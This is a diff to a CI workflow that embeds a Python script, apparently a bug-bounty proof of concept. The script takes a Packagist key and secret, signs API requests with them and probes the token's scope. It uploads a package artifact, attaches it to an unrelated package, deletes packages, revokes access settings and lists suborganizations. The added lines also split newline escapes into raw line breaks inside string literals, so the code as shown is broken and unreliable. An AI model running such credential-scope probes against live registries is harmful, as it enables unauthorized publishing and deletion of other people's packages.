@@ -52,22 +52,53 @@ jobs:
               d = {}
           if "key" in d and "secret" in d:
               key, secret = d["key"], d["secret"]
-              def signed(method, path, body=None):
+              def hdr(method, path, body=None, raw=None):
                   ts = str(int(time.time())); cn = os.urandom(20).hex()
                   params = {"timestamp": ts, "cnonce": cn, "key": key, "version": "2", "query": ""}
-                  if body is not None: params["body"] = json.dumps(body)
+                  if raw is not None: params["body"] = raw.decode("latin-1")
+                  elif body is not None: params["body"] = json.dumps(body)
                   items = sorted(params.items(), key=lambda p: p[0])
-                  sts = method + "\npackagist.com\n" + path + "\n" + "&".join(urllib.parse.quote(k, safe="") + "=" + urllib.parse.quote(v, safe="") for k, v in items)
-                  sig = base64.b64encode(hmac.new(secret.encode(), sts.encode(), hashlib.sha256).digest()).decode()
+                  sts = method + "
+packagist.com
+" + path + "
+" + "&".join(urllib.parse.quote(k, safe="") + "=" + urllib.parse.quote(v, safe="") for k, v in items)
+                  sig = base64.b64encode(hmac.new(secret.encode(), sts.encode("utf-8"), hashlib.sha256).digest()).decode()
                   return "PACKAGIST-HMAC-SHA256 Key=%s, Timestamp=%s, Cnonce=%s, Version=2, Signature=%s" % (key, ts, cn, sig)
-              s, b = req("https://packagist.com/api/packages/", "GET", auth=signed("GET", "/api/packages/"))
-              print("scope GET /api/packages/:", s, red(b))
-              s, b = req("https://packagist.com/api/teams/", "GET", auth=signed("GET", "/api/teams/"))
-              print("scope GET /api/teams/:", s, red(b))
-              s, b = req("https://packagist.com/api/tokens/", "POST", {"description": "bb-tp-scope", "access": "read", "teamId": 358295}, auth=signed("POST", "/api/tokens/", {"description": "bb-tp-scope", "access": "read", "teamId": 358295}))
-              print("scope POST /api/tokens/ (buat token):", s, red(b))
-              s, b = req("https://packagist.com/api/vendor-bundles/", "POST", {"name": "bb-tp-scope"}, auth=signed("POST", "/api/vendor-bundles/", {"name": "bb-tp-scope"}))
-              print("scope POST /api/vendor-bundles/:", s, red(b))
-              s, b = req("https://packagist.com/api/credentials/", "GET", auth=signed("GET", "/api/credentials/"))
-              print("scope GET /api/credentials/:", s, red(b))
+              def req(url, method="POST", body=None, raw=None, extra=None):
+                  h = {"User-Agent": "bb-research-poc", "Accept": "application/json"}
+                  p = urllib.parse.urlsplit(url).path
+                  h["Authorization"] = hdr(method, p, body, raw)
+                  data = raw if raw is not None else (json.dumps(body).encode() if body is not None else None)
+                  if raw is not None: h["Content-Type"] = "application/zip"
+                  elif body is not None: h["Content-Type"] = "application/json"
+                  if extra: h.update(extra)
+                  r = urllib.request.Request(url, data=data, headers=h, method=method)
+                  try:
+                      resp = urllib.request.urlopen(r, timeout=40); return resp.status, resp.read().decode("utf-8", "replace")
+                  except urllib.error.HTTPError as e:
+                      return e.code, e.read().decode("utf-8", "replace")
+              import zipfile, io
+              zbuf = io.BytesIO()
+              with zipfile.ZipFile(zbuf, "w") as z:
+                  z.writestr("composer.json", json.dumps({"name": "bb-bugbounty-packagist-poc/poc-pub", "version": "1.0." + str(int(time.time()) % 1000), "type": "library"}))
+              zbytes = zbuf.getvalue()
+              s, b = req("https://packagist.com/api/packages/artifacts/", raw=zbytes, extra={"X-FILENAME": "poc-pub-scope.zip"})
+              print("publish1 upload artefak:", s, red(b)[:160])
+              try: aid = json.loads(b).get("id")
+              except Exception: aid = None
+              if aid:
+                  s, b = req("https://packagist.com/api/packages/bb-bugbounty-packagist-poc%2Fpoc-pub/artifacts/", body={"artifactIds": [aid]})
+                  print("publish2 attach ke paket KONFIGURASI:", s, red(b)[:160])
+                  s, b = req("https://packagist.com/api/packages/bb-bugbounty-packagist-poc%2Fpoc-other/artifacts/", body={"artifactIds": [aid]})
+                  print("scope attach ke paket LAIN (poc-other):", s, red(b)[:160])
+              s, b = req("https://packagist.com/api/packages/bb-bugbounty-packagist-poc%2Fpoc-other/", "DELETE")
+              print("scope DELETE paket lain:", s, red(b)[:160])
+              s, b = req("https://packagist.com/api/packages/bb-bugbounty-packagist-poc%2Fpoc-pub/", "DELETE")
+              print("scope DELETE paket konfigurasi:", s, red(b)[:160])
+              s, b = req("https://packagist.com/api/packages/bb-bugbounty-packagist-poc%2Fpoc-pub/", "PUT", {"defaultSubrepositoryAccess": "no-access"})
+              print("scope PUT paket konfigurasi:", s, red(b)[:160])
+              s, b = req("https://packagist.com/api/packages/", "POST", {"repoType": "artifact", "artifactIds": [aid or 0]})
+              print("scope POST /api/packages/ (buat paket baru):", s, red(b)[:160])
+              s, b = req("https://packagist.com/api/suborganizations/", "GET")
+              print("scope GET /api/suborganizations/:", s, red(b)[:160])
           PY
